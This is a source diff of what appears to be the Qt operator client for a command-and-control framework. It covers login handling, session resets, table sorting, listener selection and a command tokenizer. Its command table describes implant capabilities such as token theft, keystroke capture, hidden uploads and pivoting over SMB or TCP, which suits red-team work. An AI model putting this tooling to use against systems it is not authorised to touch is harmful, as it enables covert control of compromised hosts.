@@ -1209,35 +1509,43 @@ void MainWindow::handleTabMouse(QMouseEvent *mouse)
 
 QWidget *MainWindow::detachTabAt(int index)
 {
-    QWidget *page = m_rightTabs->widget(index);
+    return detachTabAt(index, /*bottom=*/false);
+}
+
+QWidget *MainWindow::detachTabAt(int index, bool bottom)
+{
+    QTabWidget *tabs = bottom ? m_bottomTabs : m_rightTabs;
+    const QList<QWidget *> &order = bottom ? m_bottomTabOrder : m_tabOrder;
+    QWidget *page = tabs->widget(index);
     if (!page) {
         return nullptr;
     }
-    const QString title = m_rightTabs->tabText(index);
-    const QString tip = m_rightTabs->tabToolTip(index);
+    const QString title = tabs->tabText(index);
+    const QString tip = tabs->tabToolTip(index);
     // removeTab drops the tab but leaves the page alive (hidden inside the
     // widget's internal stack); re-parenting it out detaches it fully. The
     // × button is parked (unhooked, hidden) first so removeTab doesn't
     // delete it, and carried into the re-dock callback.
-    auto *button = parkTabCloseButton(m_rightTabs, index);
-    m_rightTabs->removeTab(index);
+    auto *button = parkTabCloseButton(tabs, index);
+    tabs->removeTab(index);
     page->setParent(nullptr);
     updateTabToggles(); // floating = unchecked in the View menu
-    return spawnDetachedWindow(page, title, [this, page, title, tip, button]() {
+    return spawnDetachedWindow(page, title, [this, page, title, tip, button,
+                                             tabs, order]() {
         int target = 0;
-        for (QWidget *prior : m_tabOrder) {
+        for (QWidget *prior : order) {
             if (prior == page) {
                 break;
             }
-            if (m_rightTabs->indexOf(prior) >= 0) {
+            if (tabs->indexOf(prior) >= 0) {
                 ++target;
             }
         }
-        m_rightTabs->insertTab(target, page, title);
-        m_rightTabs->setTabToolTip(target, tip);
-        m_rightTabs->tabBar()->setTabButton(target, QTabBar::RightSide,
-                                            button); // the page's own ×
-        m_rightTabs->setCurrentIndex(target);
+        tabs->insertTab(target, page, title);
+        tabs->setTabToolTip(target, tip);
+        tabs->tabBar()->setTabButton(target, QTabBar::RightSide,
+                                     button); // the page's own ×
+        tabs->setCurrentIndex(target);
         updateTabToggles(); // re-docked = checked again
     });
 }
@@ -1247,16 +1555,22 @@ QWidget *MainWindow::detachTabAt(int index)
 void MainWindow::applyLogin(const QUrl &url, const QString &username,
                             const QString &apiKey)
 {
-    m_host = url.host();
-    m_port = url.port();
+    // The FULL normalized origin (scheme + host + port + path prefix) is
+    // kept — the old code retained only host()/port() and rebuilt every
+    // later REST/WS URL as plaintext http/ws, silently downgrading an
+    // https login (audit §1.1).
+    const QUrl previousBase = m_baseUrl;
+    m_baseUrl = url;
+    m_username = username;
     m_apiToken = apiKey;
-    // The status-bar label IS the connection string now: "user -
-    // server:port". Its colour carries the state (updateConnectionState
-    // flips it red the moment a connect attempt starts, green once the
-    // hub answers).
-    m_connLabel->setText(QStringLiteral("%1 - %2:%3")
-                             .arg(username, m_host)
-                             .arg(m_port));
+    // Logging into a DIFFERENT server must not mix the previous
+    // server's cached state with the new one (audit §1.4): every list
+    // cache, per-agent scrap, console buffer and the rehydration set is
+    // cleared. Same-origin reconnects keep their caches.
+    if (previousBase.isValid() && previousBase != url) {
+        resetSessionState();
+    }
+    updateConnLabel();
     updateStatusMessageLayout();
     connectToServer();
 }
@@ -1264,43 +1578,184 @@ void MainWindow::applyLogin(const QUrl &url, const QString &username,
 // Recolours the status-bar connection label: green while the event hub
 // is connected, red once it drops. The QSS colours key off the dynamic
 // "connected" property, so the label is re-polished on every change to
-// make the selector re-evaluate.
+// make the selector re-evaluate. The TEXT also carries the last REST
+// health: the label used to reflect only the WebSocket, so it stayed
+// green while REST was unauthorized or unavailable (audit §6.9).
 void MainWindow::updateConnectionState(bool connected)
+{
+    // The label's colour rides the hub's live state; the text (which
+    // also carries the REST health) is rebuilt in one place.
+    m_hubConnectedFlag = connected;
+    updateConnLabel();
+}
+
+void MainWindow::updateConnLabel()
 {
     if (!m_connLabel) {
         return;
     }
+    const bool connected = m_hubConnectedFlag;
     m_connLabel->setProperty("connected", connected);
     m_connLabel->style()->unpolish(m_connLabel);
     m_connLabel->style()->polish(m_connLabel);
+    QString text;
+    if (!m_baseUrl.isEmpty()) {
+        text = QStringLiteral("%1 - %2")
+                   .arg(m_username, serverurl::displayHostPort(m_baseUrl));
+    } else {
+        text = QStringLiteral("disconnected");
+    }
+    if (m_restError) {
+        text += QStringLiteral(" (REST error)");
+    }
+    if (m_connLabel->text() != text) {
+        m_connLabel->setText(text);
+    }
+    m_connLabel->setToolTip(
+        QStringLiteral("Server connection\n%1\n"
+                       "green: event hub connected · red: disconnected "
+                       "(the WebSocket reconnects automatically)\n"
+                       "%2")
+            .arg(text,
+                 m_restError
+                     ? QStringLiteral("the last REST call failed — the "
+                                       "hub may be up while the API is "
+                                       "unauthorized")
+                     : QString()));
     m_connLabel->update();
+    updateStatusMessageLayout();
 }
 
 void MainWindow::connectToServer()
 {
     // The login dialog validated the URL/port and handed out the key;
-    // an empty host/token just means nobody has logged in yet. The one
+    // an empty origin/token just means nobody has logged in yet. The one
     // pre-login guard: standard guard tier (uicommon.h policy), its own
     // "log in first" wording rather than the guards' "connect first".
-    if (m_host.isEmpty() || m_apiToken.isEmpty()) {
+    if (m_baseUrl.isEmpty() || m_apiToken.isEmpty()) {
         showStatusMessage(QStringLiteral("log in first"), kStatusGuardMs);
         return;
     }
 
-    m_api.setEndpoint(m_host, m_port, m_apiToken);
-    m_ws.start(m_host, m_port, m_apiToken);
-    appendConsole(QStringLiteral("connecting to %1:%2").arg(m_host).arg(m_port));
+    // The FULL origin goes to both clients (scheme included — an https
+    // login stays https/wss for every later call, audit §1.1). ApiClient
+    // bumps its endpoint generation, so replies still in flight from a
+    // previous server are dropped when they land.
+    m_api.setEndpoint(m_baseUrl, m_apiToken);
+    m_ws.start(m_baseUrl, m_apiToken);
+    appendConsole(QStringLiteral("connecting to %1").arg(
+        serverurl::displayHostPort(m_baseUrl)));
     refreshAgents();
     refreshListeners();
     refreshPayloads();
     refreshBofs();
     refreshDotnets();
+    refreshLoaders();
+    // Bind-address list for the bind dropdowns (the dialogs fall back to
+    // the static pair until it lands).
+    refreshBindAddresses();
     // Payload hosting settings (the Payloads tab's status label + the
     // context menu's URL copy build from them).
     m_api.fetchHosting();
     // Seed the Event log tab with the server's persisted audit history
     // (logins, task completions); live events stream in over the hub.
+    // The buffer is cleared first and live events queue behind the
+    // fetch, so a manual reconnect (File → Connect) re-seeds instead of
+    // appending a second copy of the same history (audit §1.4).
+    m_eventLog.clear();
+    m_eventKeys.clear();
+    m_eventLogTable->setRowCount(0);
+    m_seededLiveEvents.clear();
+    m_seedingEvents = true;
     m_api.listEvents(QString(), 200);
+}
+
+// Reconnect reconciliation (audit §1.4): the hub has no replay cursor,
+// so every current-state resource the missed events could have changed
+// is re-fetched, and the audit history is re-seeded (dedup against the
+// buffered rows keeps the live entries that arrived during the fetch
+// window from doubling).
+void MainWindow::resyncAfterReconnect()
+{
+    appendConsole(QStringLiteral("event hub reconnected — resyncing state"));
+    refreshAgents();
+    refreshListeners();
+    refreshPayloads();
+    refreshBofs();
+    refreshDotnets();
+    refreshLoaders();
+    refreshBindAddresses();
+    m_api.fetchHosting();
+    if (!m_selectedAgentId.isEmpty()) {
+        m_api.getAgent(m_selectedAgentId);
+        m_api.listAgentTasks(m_selectedAgentId, 100);
+        m_api.listScreenshots(m_selectedAgentId);
+        m_api.listDownloads(m_selectedAgentId);
+    }
+    // History re-seed: clear + refetch, with the dedup keys keeping any
+    // row that was buffered AND appears in the history from doubling.
+    m_eventLog.clear();
+    m_eventKeys.clear();
+    m_eventLogTable->setRowCount(0);
+    m_seededLiveEvents.clear();
+    m_seedingEvents = true;
+    m_api.listEvents(QString(), 200);
+}
+
+// Fresh-session state for a login against a different server origin
+// (audit §1.4): nothing from the previous server may leak into the new
+// session's views.
+void MainWindow::resetSessionState()
+{
+    m_agents = QJsonArray{};
+    m_listeners = QJsonArray{};
+    m_payloads = QJsonArray{};
+    m_bofs = QJsonArray{};
+    m_dotnets = QJsonArray{};
+    m_bindAddresses.clear();
+    m_selectedListenerId.clear();
+    m_rehydrated.clear();
+    m_agentLogs.clear();
+    m_generalLog.clear();
+    m_agentCwd.clear();
+    m_commandCwd.clear();
+    m_selectedAgentId.clear();
+    m_selectedAgentName.clear();
+    m_selectedAgentJson = QJsonObject{};
+    m_consoleDispatches.clear();
+    m_commandHistory.clear();
+    m_historyPos = -1;
+    m_hosting = QJsonObject{};
+    m_restError = false;
+    m_eventLog.clear();
+    m_eventKeys.clear();
+    m_seededLiveEvents.clear();
+    m_lastRows.clear();
+    updateStatusCounts();
+    populateAgentsTable(m_agents);
+    populateListenersTable(m_listeners);
+    populatePayloadsTable(m_payloads);
+    populateArtifactTable(m_bofsTable, m_bofs);
+    populateArtifactTable(m_dotnetsTable, m_dotnets, true);
+    m_graphView->setAgents(m_agents);
+    m_graphView->setListeners(m_listeners);
+    m_graphView->setSelectedAgent(QString());
+    for (const QString &agentId : m_filesBrowser->cachedAgents()) {
+        m_filesBrowser->dropAgent(agentId);
+    }
+    for (const QString &agentId : m_processTree->cachedAgents()) {
+        m_processTree->dropAgent(agentId);
+    }
+    for (const QString &agentId : m_screenshotsViewer->cachedAgents()) {
+        m_screenshotsViewer->dropAgent(agentId);
+    }
+    for (const QString &agentId : m_downloadsViewer->cachedAgents()) {
+        m_downloadsViewer->dropAgent(agentId);
+    }
+    populateTasksTable({});
+    m_commandBar->setVisible(false);
+    renderConsole();
+    updateHostingStatusLabel();
 }
 
 // ------------------------------------------------------------------- agents
@@ -1470,13 +1925,17 @@ void MainWindow::populateAgentsTable(const QJsonArray &agents)
         }
         m_agentsTable->setItem(row, 8, procItem);
         // The implant's process id, from the same os_info blob. "-"
-        // until the agent first checks in.
+        // until the agent first checks in. The numeric value rides
+        // Qt::UserRole+1 so header sorting can compare numbers instead
+        // of display text (audit §7.4).
         const QJsonValue pidVal = osInfo.value(QStringLiteral("pid"));
-        m_agentsTable->setItem(
-            row, 9,
-            new QTableWidgetItem(pidVal.isDouble()
-                                     ? QString::number(pidVal.toInt())
-                                     : QStringLiteral("-")));
+        auto *pidItem = new QTableWidgetItem(
+            pidVal.isDouble() ? QString::number(pidVal.toInteger())
+                              : QStringLiteral("-"));
+        if (pidVal.isDouble()) {
+            pidItem->setData(Qt::UserRole + 1, pidVal.toInteger());
+        }
+        m_agentsTable->setItem(row, 9, pidItem);
         // NULL last_seen means provisioned but never checked in yet. The
         // counter column shows the live age; the timestamp rides along in
         // the item so updateAgentsSeenAges() can recompute it every
@@ -1492,6 +1951,10 @@ void MainWindow::populateAgentsTable(const QJsonArray &agents)
                 : QStringLiteral("(pending)"));
         if (seenUtc.isValid()) {
             seenItem->setData(Qt::UserRole, seenUtc);
+            // Numeric sort key for the counter column (audit §7.4):
+            // "10s" before "9s" is text ordering, not age ordering.
+            seenItem->setData(Qt::UserRole + 1,
+                              seenUtc.toMSecsSinceEpoch());
         }
         m_agentsTable->setItem(row, 10, seenItem);
         // The counter's absolute counterpart: when exactly the implant
@@ -1502,10 +1965,18 @@ void MainWindow::populateAgentsTable(const QJsonArray &agents)
                                      ? seenUtc.toLocalTime().toString(
                                            QStringLiteral("yyyy-MM-dd HH:mm:ss"))
                                      : QStringLiteral("-")));
-        m_agentsTable->setItem(row, 12, new QTableWidgetItem(
-                                            QString::number(agent.value(QStringLiteral("sleep")).toInt())));
-        m_agentsTable->setItem(row, 13, new QTableWidgetItem(QString::number(
-                                            agent.value(QStringLiteral("pending_tasks")).toInt())));
+        // Sleep / Pending: numeric sort keys ride Qt::UserRole+1 (the
+        // display text is what QTableWidget would otherwise sort by —
+        // "100" before "20", audit §7.4).
+        const qint64 sleepSec = jsonId(agent.value(QStringLiteral("sleep")), 0);
+        auto *sleepItem = new QTableWidgetItem(QString::number(sleepSec));
+        sleepItem->setData(Qt::UserRole + 1, sleepSec);
+        m_agentsTable->setItem(row, 12, sleepItem);
+        const qint64 pendingCount =
+            jsonId(agent.value(QStringLiteral("pending_tasks")), 0);
+        auto *pendingItem = new QTableWidgetItem(QString::number(pendingCount));
+        pendingItem->setData(Qt::UserRole + 1, pendingCount);
+        m_agentsTable->setItem(row, 13, pendingItem);
         // Beacon->beacon pivot attribution: the parent whose listener
         // relayed this implant's first check-in. "-" = direct connection;
         // a stale cache (parent row not in this list) falls back to the
@@ -1535,12 +2006,26 @@ void MainWindow::populateAgentsTable(const QJsonArray &agents)
     m_agentsTable->blockSignals(false);
     m_agentsTable->setSortingEnabled(true);
 
-    // Restore the selection across refreshes.
+    // Restore the selection across refreshes. The selected implant's
+    // full record is looked up by id (the table's row order need not
+    // match the feed's after a re-sort), so the detail cache (prompt
+    // attribution, sleep/jitter prefill) is refreshed here too — an
+    // agent_updated that arrives while the row is ALREADY selected
+    // never fires currentCellChanged, and the old early-return left the
+    // stale record in place (audit §3.2).
     if (!m_selectedAgentId.isEmpty()) {
         for (int r = 0; r < m_agentsTable->rowCount(); r++) {
             if (m_agentsTable->item(r, 0) &&
                 m_agentsTable->item(r, 0)->data(Qt::UserRole).toString() == m_selectedAgentId) {
                 m_agentsTable->setCurrentCell(r, 0);
+                break;
+            }
+        }
+        for (const QJsonValue &value : agents) {
+            const QJsonObject agent = value.toObject();
+            if (agent.value(QStringLiteral("id")).toString() == m_selectedAgentId) {
+                m_selectedAgentJson = agent;
+                updateCommandPrompt();
                 break;
             }
         }
@@ -1568,6 +2053,85 @@ void MainWindow::updateAgentsSeenAges()
             item->setText(text);
         }
     }
+    // The counter's TEXT changed, so a text sort is stale; re-apply the
+    // numeric ordering when that column is the active one.
+    if (m_agentsTable->horizontalHeader()->sortIndicatorSection() == 10 &&
+        m_agentsTable->isSortingEnabled()) {
+        resortAgentsColumn(10, m_agentsTable->horizontalHeader()
+                                   ->sortIndicatorOrder());
+    }
+}
+
+// Numeric re-sort of the agents table's display-string columns (audit
+// §7.4): QTableWidget compares display TEXT, which orders "100" before
+// "20" and "10s" before "9s". The populate pass stores the numeric
+// value on Qt::UserRole+1; this pass re-orders the rows by it once
+// Qt's text sort has landed (sortIndicatorChanged fires after). Rows
+// without a numeric key (e.g. "(pending)") sort after every keyed row.
+void MainWindow::resortAgentsColumn(int column, Qt::SortOrder order)
+{
+    const bool numeric = column == 9 || column == 10 || column == 12 ||
+                         column == 13;
+    if (!numeric || !m_agentsTable->isSortingEnabled()) {
+        return;
+    }
+    const int rows = m_agentsTable->rowCount();
+    if (rows < 2) {
+        return;
+    }
+    // Gather each row's index, then re-insert the rows in numeric
+    // order. The items move with their rows (takeItem/setItem), so no
+    // per-cell data is rebuilt.
+    QList<int> indices;
+    indices.reserve(rows);
+    for (int r = 0; r < rows; ++r) {
+        indices.append(r);
+    }
+    const bool ascending = order == Qt::AscendingOrder;
+    std::stable_sort(indices.begin(), indices.end(),
+                     [this, column, ascending](int a, int b) {
+                         const QTableWidgetItem *ia =
+                             m_agentsTable->item(a, column);
+                         const QTableWidgetItem *ib =
+                             m_agentsTable->item(b, column);
+                         const bool hasA =
+                             ia && ia->data(Qt::UserRole + 1).canConvert<qint64>();
+                         const bool hasB =
+                             ib && ib->data(Qt::UserRole + 1).canConvert<qint64>();
+                         if (hasA != hasB) {
+                             return hasA; // keyed rows first, both orders
+                         }
+                         if (!hasA) {
+                             return false;
+                         }
+                         const qint64 ka = ia->data(Qt::UserRole + 1).toLongLong();
+                         const qint64 kb = ib->data(Qt::UserRole + 1).toLongLong();
+                         return ascending ? ka < kb : ka > kb;
+                     });
+    m_agentsTable->setSortingEnabled(false);
+    m_agentsTable->blockSignals(true);
+    const int columns = m_agentsTable->columnCount();
+    // Detach every row's items, then re-insert in the sorted order.
+    QList<QList<QTableWidgetItem *>> detached;
+    detached.reserve(rows);
+    for (int r = 0; r < rows; ++r) {
+        QList<QTableWidgetItem *> rowItems;
+        rowItems.reserve(columns);
+        for (int c = 0; c < columns; ++c) {
+            rowItems.append(m_agentsTable->takeItem(r, c));
+        }
+        detached.append(rowItems);
+    }
+    for (int i = 0; i < indices.size(); ++i) {
+        const QList<QTableWidgetItem *> &rowItems = detached.at(indices.at(i));
+        for (int c = 0; c < columns; ++c) {
+            if (rowItems.at(c)) {
+                m_agentsTable->setItem(i, c, rowItems.at(c));
+            }
+        }
+    }
+    m_agentsTable->blockSignals(false);
+    m_agentsTable->setSortingEnabled(true);
 }
 
 void MainWindow::showStatusMessage(const QString &message, int timeoutMs)
@@ -1598,9 +2162,13 @@ ShowStatusMessage MainWindow::statusMessageSink()
 // split between 5000 and 6000 before this unification). *consoleLine*
 // names the saved artifact for the console ("saved <path>" for the
 // Downloads-tab save, "payload saved to <path>" for the payload download).
+// The event-log row is the record that survives a console clear and a
+// selection switch (audit §6.9: with an implant selected, the general
+// console the line went to is not on screen).
 void MainWindow::notifySavedFile(const QString &path, const QString &consoleLine)
 {
     appendConsole(consoleLine);
+    recordClientEvent(QStringLiteral("file saved"), consoleLine);
     showStatusMessage(QStringLiteral("saved %1").arg(path), kStatusErrorMs);
 }
 
@@ -1699,6 +2267,7 @@ void MainWindow::updateStatusCounts()
 
 void MainWindow::onAgentsReceived(const QJsonArray &agents)
 {
+    m_restError = false; // a healthy REST round trip clears the label flag
     m_agents = agents; // cached so a later listener refresh can re-resolve
     updateStatusCounts();
     populateAgentsTable(agents);
@@ -1717,8 +2286,16 @@ void MainWindow::onAgentRowChanged(int row, int)
     const QString id = item->data(Qt::UserRole).toString();
     if (id == m_selectedAgentId) {
         return; // selection re-applied by a refresh; detail already loaded
+        // (populateAgentsTable refreshes the cached record when the row
+        // is re-selected, so an agent_updated never goes stale here)
     }
     m_selectedAgentId = id;
+    // Selection-scoped detail state belongs to the PREVIOUS selection
+    // until the new implant's detail lands: clear it up front so the
+    // prompt's parent attribution and the sleep/jitter prefill never
+    // show the old implant's values for the new one (audit §3.2).
+    m_selectedAgentName.clear();
+    m_selectedAgentJson = QJsonObject{};
     // The graph mirrors the table's selection (loop-free: the graph's
     // setSelectedAgent emits nothing back).
     m_graphView->setSelectedAgent(id);
@@ -1739,7 +2316,6 @@ void MainWindow::onAgentRowChanged(int row, int)
     // Cobalt Strike style: the command bar appears for the selected implant,
     // the console switches to that implant's own log, and the prompt picks
     // up that implant's working directory.
-    m_selectedAgentName.clear();
     m_commandCwd = m_agentCwd.value(id);
     updateCommandPrompt();
     m_commandBar->setVisible(true);
@@ -1750,7 +2326,10 @@ void MainWindow::onAgentRowChanged(int row, int)
     // session record for every implant (console transcript, ps snapshot,
     // directory listings, cwd — docs/protocol.md "Session state"); fetch
     // it the first time this implant is selected so a client restart (or
-    // a switch away and back) restores the working view.
+    // a switch away and back) restores the working view. The set entry
+    // marks the ATTEMPT; a failed fetch removes it again (sessionFailed)
+    // so the next selection retries instead of skipping recovery
+    // forever (audit §3.1).
     if (!m_rehydrated.contains(id)) {
         m_rehydrated.insert(id);
         m_api.fetchAgentSession(id);
@@ -1821,6 +2400,33 @@ void MainWindow::scheduleListenerRefresh()
     m_listenerRefreshTimer.start();
 }
 
+// Bind-address list (GET /api/v1/bind-addresses): the source of truth for
+// the ListenerDialog/HostingDialog bind dropdowns. Fetched with the other
+// current-state lists (connect + resync); a failure rides the shared
+// apiError presentation (transient status + event log — no modal for a
+// routine fetch failure) and the dialogs keep their static fallback.
+void MainWindow::refreshBindAddresses()
+{
+    if (!m_api.isConfigured()) {
+        return;
+    }
+    m_api.listBindAddresses();
+}
+
+void MainWindow::onBindAddressesReceived(const QJsonArray &addresses)
+{
+    // Trim and drop non-string/empty entries; the server's order is kept
+    // (it is the source of truth, not a suggestion to re-sort).
+    QStringList cleaned;
+    for (const QJsonValue &value : addresses) {
+        const QString address = value.toString().trimmed();
+        if (!address.isEmpty() && !cleaned.contains(address)) {
+            cleaned << address;
+        }
+    }
+    m_bindAddresses = cleaned;
+}
+
 void MainWindow::onListenersReceived(const QJsonArray &listeners)
 {
     m_listeners = listeners;
@@ -1846,6 +2452,8 @@ void MainWindow::populateListenersTable(const QJsonArray &listeners)
         const QJsonObject listener = value.toObject();
         const QString id = listener.value(QStringLiteral("id")).toString();
         const bool enabled = listener.value(QStringLiteral("enabled")).toBool();
+        const bool smb = listener.value(QStringLiteral("kind")).toString() ==
+                         QLatin1String("smb");
 
         auto *nameItem = new QTableWidgetItem(listener.value(QStringLiteral("name")).toString());
         nameItem->setData(Qt::UserRole, id);
@@ -1853,9 +2461,13 @@ void MainWindow::populateListenersTable(const QJsonArray &listeners)
         nameItem->setData(Qt::UserRole + 1, QVariant::fromValue(listener));
         m_listenersTable->setItem(row, 0, nameItem);
         m_listenersTable->setItem(
-            row, 1, new QTableWidgetItem(listener.value(QStringLiteral("host")).toString()));
+            row, 1, new QTableWidgetItem(smb
+                ? listener.value(QStringLiteral("pipe_path")).toString()
+                : listener.value(QStringLiteral("host")).toString()));
         m_listenersTable->setItem(
-            row, 2, new QTableWidgetItem(QString::number(listener.value(QStringLiteral("port")).toInt())));
+            row, 2, new QTableWidgetItem(smb
+                ? QStringLiteral("-")
+                : QString::number(listener.value(QStringLiteral("port")).toInt())));
         const QString kind = listener.value(QStringLiteral("kind")).toString(QStringLiteral("http"));
         auto *kindItem = new QTableWidgetItem(kind);
         if (kind == QStringLiteral("dns")) {
@@ -1921,35 +2533,45 @@ void MainWindow::onListenerRowChanged(int row, int)
         return;
     }
     const QString id = item->data(Qt::UserRole).toString();
+    const QJsonObject listener = item->data(Qt::UserRole + 1).toJsonObject();
     if (id == m_selectedListenerId) {
-        return; // selection re-applied by a refresh; state already current
+        // Selection re-applied by a refresh: the row's record may still
+        // have moved (another client toggled the kill switch), so the
+        // Enable/Disable button is re-synced from it instead of keeping
+        // the opposite of the actual state (audit §3.2).
+        m_toggleListenerButton->setText(
+            listener.value(QStringLiteral("enabled")).toBool()
+                ? QStringLiteral("Disable")
+                : QStringLiteral("Enable"));
+        return;
     }
     m_selectedListenerId = id;
-    const QJsonObject listener = item->data(Qt::UserRole + 1).toJsonObject();
     m_toggleListenerButton->setText(listener.value(QStringLiteral("enabled")).toBool()
                                         ? QStringLiteral("Disable")
                                         : QStringLiteral("Enable"));
 }
 
+// The tracked selection (m_selectedListenerId), NOT the table's current
+// row: after a deletion the table can still show the dead row until the
+// refresh lands, and Edit/Toggle/Generate/Delete must not keep operating
+// on it (audit §3.4). The record resolves from the cached list rows.
 QString MainWindow::selectedListenerId() const
 {
-    if (!m_listenersTable || m_listenersTable->currentRow() < 0) {
-        return {};
-    }
-    QTableWidgetItem *item = m_listenersTable->item(m_listenersTable->currentRow(), 0);
-    return item ? item->data(Qt::UserRole).toString() : QString();
+    return m_selectedListenerId;
 }
 
 QJsonObject MainWindow::selectedListener() const
 {
-    if (!m_listenersTable || m_listenersTable->currentRow() < 0) {
+    if (m_selectedListenerId.isEmpty()) {
         return {};
     }
-    QTableWidgetItem *item = m_listenersTable->item(m_listenersTable->currentRow(), 0);
-    if (!item) {
-        return {};
+    for (const QJsonValue &value : m_listeners) {
+        const QJsonObject listener = value.toObject();
+        if (listener.value(QStringLiteral("id")).toString() == m_selectedListenerId) {
+            return listener;
+        }
     }
-    return item->data(Qt::UserRole + 1).toJsonObject();
+    return {};
 }
 
 void MainWindow::addListener()
@@ -1957,9 +2579,16 @@ void MainWindow::addListener()
     if (!requireConnection(statusMessageSink(), m_api.isConfigured())) {
         return;
     }
-    ListenerDialog dialog(this);
+    ListenerDialog dialog(this, m_bindAddresses);
     if (dialog.exec() == QDialog::Accepted) {
-        m_api.createListener(dialog.fields());
+        const QJsonObject fields = dialog.fields();
+        // Creation-time "enabled" workaround (audit §6.13): remember the
+        // intent; the listenerCreated handler issues the disabling PATCH
+        // when the server's create path lands the row enabled.
+        m_pendingListenerDisabled =
+            fields.contains(QStringLiteral("enabled")) &&
+            !fields.value(QStringLiteral("enabled")).toBool();
+        m_api.createListener(fields);
     }
 }
 
@@ -1970,7 +2599,7 @@ void MainWindow::editListener()
                           QStringLiteral("a listener"))) {
         return;
     }
-    ListenerDialog dialog(this);
+    ListenerDialog dialog(this, m_bindAddresses);
     dialog.setListener(listener);
     if (dialog.exec() == QDialog::Accepted) {
         m_api.patchListener(listener.value(QStringLiteral("id")).toString(), dialog.fields());
@@ -2045,16 +2674,17 @@ const CommandSpec commandSpecs[] = {
     {"ls", "ls [path] | dir [path]", "list a directory (default: cwd)"},
     {"cat", "cat <path> | type <path>", "show a file"},
     {"download", "download <path>", "download a file (base64 result)"},
-    {"upload", "upload [--hidden] <local> <remote>",
-     "upload a local file (base64)"},
+    {"upload", "upload [--hidden] [--no-overwrite] <local> <remote>",
+     "upload a local file (base64); --no-overwrite keeps an existing "
+     "remote file intact (default: overwrite)"},
     {"del", "del <path>", "delete a file or empty dir"},
     {"cd", "cd <path>", "change the implant's directory"},
     {"ps", "ps", "process list"},
     {"privs", "privs", "current privileges"},
     {"screenshot", "screenshot", "virtual-desktop screenshot"},
     {"spawn", "spawn <path> [args...]", "spawn a process"},
-    {"spawnas", "spawnas <pid> <path> [args...]",
-     "spawn with a token (from pid)"},
+    {"spawnas", "spawnas <pid> [path] [args...]",
+     "spawn with a token (from pid); no path = the implant's default"},
     {"token", "token steal [pid] [label]",
      "steal a process token into the implant's vault (no pid = the "
      "implant's own; a numeric first arg is a pid, anything else a "
@@ -2078,10 +2708,10 @@ const CommandSpec commandSpecs[] = {
      "keystroke capture. start: begin capture (optional interval: "
      "auto-flush every N seconds); flush: keys seen since the last "
      "report; stop: full buffer, capture ends"},
-    {"pivot", "pivot <port> [bind]",
-     "beacon->beacon pivot: listen on <port> (optional bind address, "
-     "default 127.0.0.1); point a tcp-transport implant at it to "
-     "relay its check-ins"},
+    {"pivot", "pivot tcp <port> [bind] | pivot smb <local-pipe> [--allow-all]",
+     "beacon->beacon pivot: TCP listens on <port> (optional bind address, "
+     "default 127.0.0.1); SMB creates a local named pipe. Point the matching "
+     "transport implant at the parent endpoint"},
     {"bof", "bof <name-or-id> [args...]",
      "run a stored BOF (COFF object file) in the implant; manage "
      "objects in the BOFs tab; Tab completes stored names"},
@@ -2143,6 +2773,47 @@ static QString longestCommonPrefix(const QStringList &matches)
 
 } // namespace
 
+// The command bar's `help` table as plain text: two columns — syntax on
+// the left, description on the right. Every description shares one
+// column — two spaces right of the widest syntax line — and
+// word-wraps at kDescWidth; continuation lines align under the first
+// description character. The Docs menu's Command reference topic
+// renders this same text, so the dialog and the command cannot drift.
+QString MainWindow::commandReferenceText()
+{
+    int usageWidth = 0;
+    for (const auto &row : commandSpecs) {
+        usageWidth = qMax(usageWidth,
+                          int(QString::fromLatin1(row.usage).size()));
+    }
+    const int gutter = usageWidth + 2;
+    constexpr int kDescWidth = 58;
+    QString help = QStringLiteral("commands (type into the bar, results land in "
+                                  "the console):\n");
+    // Continuation lines line up under the first description
+    // character: the row's own two-space indent plus the gutter.
+    const QString indent(gutter + 2, QLatin1Char(' '));
+    for (const auto &row : commandSpecs) {
+        const QString usage = QString::fromLatin1(row.usage);
+        const QString desc = QString::fromLatin1(row.description);
+        if (desc.isEmpty()) {
+            help += QStringLiteral("  %1\n").arg(usage);
+            continue;
+        }
+        QStringList descLines;
+        for (const QString &hard : desc.split(QLatin1Char('\n'))) {
+            wrapText(hard, kDescWidth, descLines);
+        }
+        help += QStringLiteral("  %1%2\n")
+                    .arg(usage.leftJustified(gutter), descLines.first());
+        descLines.removeFirst(); // the indented remainder below
+        for (const QString &line : descLines) {
+            help += indent + line + QLatin1Char('\n');
+        }
+    }
+    return help.trimmed();
+}
+
 void MainWindow::updateCommandPrompt()
 {
     const QString name =
@@ -2176,17 +2847,30 @@ void MainWindow::updateCommandPrompt()
     m_commandPrompt->setText(prompt + QStringLiteral(" >"));
 }
 
-// Whitespace splitter with single/double quote support, for commands that
-// take a program path plus an argument list (exec/spawn/spawnas/upload).
-QStringList MainWindow::tokenizeArgs(const QString &text)
+// Whitespace splitter with single/double quote support and backslash
+// escapes inside quotes, for commands that take a program path plus an
+// argument list (exec/spawn/spawnas/upload). *ok* (when given) reports
+// an unterminated quote: the old tokenizer silently accepted one, so a
+// malformed command line produced different arguments without a local
+// error (audit §6.4). \" and \\ are the escapes; a quote inside a quoted
+// token is written \" (quoteCommand below does this for generated
+// lines).
+QStringList MainWindow::tokenizeArgs(const QString &text, bool *ok)
 {
     QStringList tokens;
     QString current;
     bool inToken = false;
     QChar quote;
+    bool terminated = true;
+    bool escaped = false;
     for (const QChar ch : text) {
         if (!quote.isNull()) {
-            if (ch == quote) {
+            if (escaped) {
+                current.append(ch);
+                escaped = false;
+            } else if (ch == QChar::fromLatin1('\\')) {
+                escaped = true;
+            } else if (ch == quote) {
                 quote = QChar();
             } else {
                 current.append(ch);
@@ -2208,7 +2892,33 @@ QStringList MainWindow::tokenizeArgs(const QString &text)
     if (inToken) {
         tokens.append(current);
     }
+    if (!quote.isNull()) {
+        terminated = false; // the last quote never closed
+    }
+    if (ok) {
+        *ok = terminated;
+    }
     return tokens;
+}
+
+// Quotes one path/name for a generated command line: wrapped in double
+// quotes with embedded quotes/backslashes escaped the way tokenizeArgs
+// reads them back. Generated `upload` lines used to splice raw local
+// paths into quotes, so a name containing a quote character corrupted
+// the whole command (audit §6.4/§6.12).
+QString MainWindow::quoteCommand(const QString &text)
+{
+    QString escaped;
+    escaped.reserve(text.size() + 2);
+    escaped += QLatin1Char('"');
+    for (const QChar ch : text) {
+        if (ch == QLatin1Char('"') || ch == QLatin1Char('\\')) {
+            escaped += QLatin1Char('\\');
+        }
+        escaped += ch;
+    }
+    escaped += QLatin1Char('"');
+    return escaped;
 }
 
 void MainWindow::runCommand()
@@ -2218,24 +2928,32 @@ void MainWindow::runCommand()
     if (line.isEmpty()) {
         return;
     }
+    runCommandLine(line);
+}
 
-    // History: newest first; m_historyPos tracks what the line editor shows.
